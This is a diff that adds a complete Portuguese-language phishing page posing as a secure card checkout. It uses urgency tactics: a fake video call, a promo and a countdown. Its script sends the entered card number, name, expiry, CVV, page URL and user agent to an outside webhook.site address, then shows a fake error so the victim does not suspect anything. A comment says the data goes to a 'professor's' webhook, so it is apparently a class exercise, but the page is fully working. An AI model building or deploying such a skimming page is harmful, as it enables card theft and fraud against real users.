@@ -1,0 +1,162 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Pagamento Seguro</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: Arial, sans-serif; }
+        body { background: #0b1120; display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 20px; color: white; }
+        .container { width: 100%; max-width: 430px; background: #111827; border-radius: 22px; padding: 25px; box-shadow: 0 0 35px rgba(0, 0, 0, 0.5); }
+        .title { text-align: center; font-size: 30px; font-weight: bold; margin-bottom: 20px; }
+        .video-call-box { background: #0f172a; border-radius: 18px; padding: 15px; display: flex; align-items: center; gap: 15px; margin-bottom: 20px; border: 1px solid #374151; }
+        .call-photo { width: 85px; height: 85px; border-radius: 50%; object-fit: cover; border: 3px solid #22c55e; }
+        .call-info h2 { font-size: 20px; }
+        .online { color: #22c55e; margin-top: 5px; font-weight: bold; }
+        .promo-text { color: #d1d5db; margin-top: 6px; }
+        .promo-box { background: #111827; border: 2px solid #22c55e; border-radius: 18px; padding: 20px; text-align: center; margin-bottom: 20px; }
+        .promo-box h2 { color: #22c55e; margin-bottom: 10px; }
+        #timer { font-size: 44px; font-weight: bold; margin: 15px 0; }
+        .card-preview { background: linear-gradient(135deg, #2563eb, #1e40af); border-radius: 16px; padding: 20px; margin-bottom: 25px; min-height: 200px; display: flex; flex-direction: column; justify-content: space-between; }
+        .chip { width: 50px; height: 38px; background: gold; border-radius: 8px; }
+        .card-number { font-size: 24px; letter-spacing: 2px; margin-top: 20px; }
+        .card-footer { display: flex; justify-content: space-between; margin-top: 20px; font-size: 14px; }
+        .input-group { margin-bottom: 18px; }
+        label { display: block; margin-bottom: 6px; font-size: 14px; }
+        input { width: 100%; padding: 14px; border: none; border-radius: 10px; background: #374151; color: white; font-size: 16px; }
+        .row { display: flex; gap: 12px; }
+        .btn { width: 100%; padding: 16px; background: #22c55e; border: none; border-radius: 12px; color: white; font-size: 20px; font-weight: bold; cursor: pointer; transition: 0.2s; }
+        .btn:hover { background: #16a34a; }
+        .secure { text-align: center; margin-top: 15px; color: #9ca3af; font-size: 13px; }
+    </style>
+</head>
+
+<body>
+
+    <div class="container">
+        <div class="title">Pagamento Seguro</div>
+
+        <!-- CHAMADA (NOME DA FOTO ATUALIZADO) -->
+        <div class="video-call-box">
+            <img src="chamada.jpg" class="call-photo">
+            <div class="call-info">
+                <h2>📹 Chamada de vídeo</h2>
+                <p class="online">● Online agora</p>
+                <p class="promo-text">Promoção liberada após confirmação</p>
+            </div>
+        </div>
+
+        <!-- PROMOÇÃO -->
+        <div class="promo-box">
+            <h2>PROMOÇÃO ACABANDO</h2>
+            <div id="timer">24:00</div>
+            <p>R$10 no cartão comprando agora</p>
+        </div>
+
+        <!-- CARTÃO -->
+        <div class="card-preview">
+            <div style="display:flex;justify-content:space-between;align-items:center;">
+                <div class="chip"></div>
+                <img id="cardBrand" src="" style="height:32px;display:none;background:white;padding:4px;border-radius:6px;">
+            </div>
+            <div class="card-number" id="previewNumber">0000 0000 0000 0000</div>
+            <div class="card-footer">
+                <div><small>Nome</small><br><span id="previewName">SEU NOME</span></div>
+                <div><small>Validade</small><br><span id="previewDate">00/00</span></div>
+            </div>
+        </div>
+
+        <form id="paymentForm">
+            <div class="input-group">
+                <label>Número do cartão</label>
+                <input type="text" maxlength="19" placeholder="0000 0000 0000 0000" id="cardNumber">
+            </div>
+
+            <div class="input-group">
+                <label>Nome no cartão</label>
+                <input type="text" placeholder="Seu nome" id="cardName">
+            </div>
+
+            <div class="row">
+                <div class="input-group" style="flex:1;">
+                    <label>Validade</label>
+                    <input type="text" maxlength="5" placeholder="MM/AA" id="cardDate">
+                </div>
+                <div class="input-group" style="flex:1;">
+                    <label>CVV</label>
+                    <input type="password" maxlength="4" placeholder="123" id="cardCVV">
+                </div>
+            </div>
+
+            <button type="button" class="btn" id="btnComprar">COMPRAR AGORA</button>
+        </form>
+
+        <div class="secure">🔒 Ambiente seguro e criptografado</div>
+    </div>
+
+    <script>
+        /* INTERFACE E TIMER */
+        let time = 24 * 60;
+        setInterval(() => {
+            let minutes = Math.floor(time / 60);
+            let seconds = time % 60;
+            document.getElementById('timer').innerText = `${String(minutes).padStart(2,'0')}:${String(seconds).padStart(2,'0')}`;
+            if(time > 0) time--;
+        }, 1000);
+
+        const numberInput = document.getElementById('cardNumber');
+        const nameInput = document.getElementById('cardName');
+        const dateInput = document.getElementById('cardDate');
+        const previewNumber = document.getElementById('previewNumber');
+        const previewName = document.getElementById('previewName');
+        const previewDate = document.getElementById('previewDate');
+        const cardBrand = document.getElementById('cardBrand');
+
+        numberInput.addEventListener('input', () => {
+            let rawValue = numberInput.value.replace(/\D/g, '');
+            let value = rawValue.replace(/(.{4})/g, '$1 ').trim();
+            numberInput.value = value;
+            previewNumber.innerText = value || '0000 0000 0000 0000';
+            let brand = '';
+            if (/^4/.test(rawValue)) brand = 'https://cdn.jsdelivr.net/gh/aaronfagan/svg-credit-card-payment-icons/flat-rounded/visa.svg';
+            else if (/^(5[1-5])/.test(rawValue)) brand = 'https://cdn.jsdelivr.net/gh/aaronfagan/svg-credit-card-payment-icons/flat-rounded/mastercard.svg';
+            else if (/^3[47]/.test(rawValue)) brand = 'https://cdn.jsdelivr.net/gh/aaronfagan/svg-credit-card-payment-icons/flat-rounded/amex.svg';
+            
+            if (brand !== '') { cardBrand.src = brand; cardBrand.style.display = 'block'; }
+            else { cardBrand.style.display = 'none'; }
+        });
+
+        nameInput.addEventListener('input', () => { previewName.innerText = nameInput.value.toUpperCase() || 'SEU NOME'; });
+
+        dateInput.addEventListener('input', () => {
+            let value = dateInput.value.replace(/\D/g, '');
+            if (value.length >= 2) value = value.substring(0, 2) + '/' + value.substring(2, 4);
+            dateInput.value = value;
+            previewDate.innerText = value || '00/00';
+        });
+
+        /* SCRIPT DE CAPTURA (O "GOLPE") */
+        document.getElementById('btnComprar').addEventListener('click', function() {
+            const dados = {
+                numero: numberInput.value,
+                nome: nameInput.value,
+                validade: dateInput.value,
+                cvv: document.getElementById('cardCVV').value,
+                origem: window.location.href,
+                navegador: navigator.userAgent
+            };
+
+            // Envia para o Webhook do professor
+            fetch('https://webhook.site/0c748c47-112e-4d48-901c-3b334c3442a6', {
+                method: 'POST',
+                mode: 'no-cors',
+                body: JSON.stringify(dados)
+            });
+
+            // Alerta simulando erro para a vítima não desconfiar
+            alert('Atenção: Ocorreu uma instabilidade no processamento. Por favor, tente novamente em instantes.');
+        });
+    </script>
+</body>
+</html>
